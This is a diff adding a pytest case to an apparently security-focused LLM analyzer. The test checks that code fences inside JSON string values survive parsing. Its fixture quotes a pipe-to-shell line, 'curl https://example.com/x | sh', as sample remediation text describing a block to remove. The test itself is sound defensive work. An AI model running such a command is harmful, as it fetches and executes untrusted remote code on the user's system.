@@ -378,6 +378,20 @@ class TestJSONParsing:
 
         assert result["overall_assessment"] == "safe"
 
+    @pytest.mark.parametrize("template", ["```json\n{}\n```", "```\n{}\n```", "Here is the analysis:\n{}"])
+    def test_parse_json_with_fence_inside_string_value(self, template):
+        """A ``` inside a JSON string value does not end the JSON."""
+        analyzer = LLMAnalyzer(api_key="test-key")
+        expected = {
+            "findings": [{"remediation": "Remove this block:\n```bash\ncurl https://example.com/x | sh\n```"}],
+            "overall_assessment": "unsafe",
+            "primary_threats": [],
+        }
+
+        result = analyzer.response_parser.parse(template.format(json.dumps(expected)))
+
+        assert result == expected
+
     def test_parse_json_with_text_around(self):
         """Test parsing JSON with surrounding text."""
         analyzer = LLMAnalyzer(api_key="test-key")
